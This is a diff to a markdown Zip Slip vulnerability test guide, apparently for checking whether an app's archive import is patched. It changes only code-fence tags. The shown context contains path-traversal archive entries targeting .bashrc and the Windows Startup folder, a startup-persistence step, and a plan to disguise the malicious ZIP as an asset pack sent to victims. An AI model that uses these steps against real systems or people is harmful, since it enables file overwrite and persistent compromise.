@@ -36,7 +36,7 @@ Reference PoC archives: <https://github.com/snyk/zip-slip-vulnerability>
 
 Targeting specific paths:
 
-```
+```text
 # Unix separator variant
 ../../../../home/user/.bashrc
 
@@ -58,7 +58,7 @@ Targeting specific paths:
 
 ### Step 3 — Confirm Arbitrary File Write
 
-```
+```text
 # Windows
 dir C:\Temp\evil.txt
 dir "%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\"
@@ -80,7 +80,7 @@ dir "C:\Program Files\VendorName\AppName\"
 
 Import `zip-slip-win.zip` via app's archive import feature, then:
 
-```
+```text
 dir C:\Temp\evil.txt
 # Vulnerable: file exists w/ attacker-controlled content
 # Patched: file does not exist; app may raise error on import
@@ -88,7 +88,7 @@ dir C:\Temp\evil.txt
 
 ### EXPLOIT — Write to Sensitive Path
 
-```
+```text
 # Craft ZIP targeting startup folder:
 # Entry: ..\..\..\..\Users\<username>\AppData\Roaming\...\Startup\calc.bat
 # After import, reboot or logoff/on → calc.exe launches confirming startup persistence
@@ -96,7 +96,7 @@ dir C:\Temp\evil.txt
 
 ### POC — Supply Chain Distribution
 
-```
+```text
 # Package malicious ZIP as legitimate-looking asset pack
 # Host on community site or send directly to victim
 # Victim performs routine import action — no additional interaction
